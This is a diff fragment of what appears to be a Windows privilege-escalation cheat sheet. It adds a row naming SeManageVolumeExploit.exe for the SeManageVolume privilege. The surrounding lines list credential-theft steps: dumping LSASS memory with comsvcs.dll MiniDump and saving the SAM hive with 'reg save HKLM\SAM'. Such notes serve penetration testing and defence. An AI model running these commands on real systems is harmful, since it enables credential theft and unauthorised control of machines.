@@ -60,6 +60,7 @@ ipconfig /all && netstat -ano
 | SeDebugPrivilege | Dump LSASS memory for credentials | comsvcs.dll MiniDump |
 | SeTakeOwnership | Take ownership of any file/object | `takeown` + `icacls` |
 | SeLoadDriver | Load malicious kernel driver | Custom driver exploit |
+| SeManageVolume | SeManageVolumeExploit | SeManageVolumeExploit.exe | 
 
 ```powershell
 C:\Users\Name\Desktop> reg save HKLM\SAM SAM
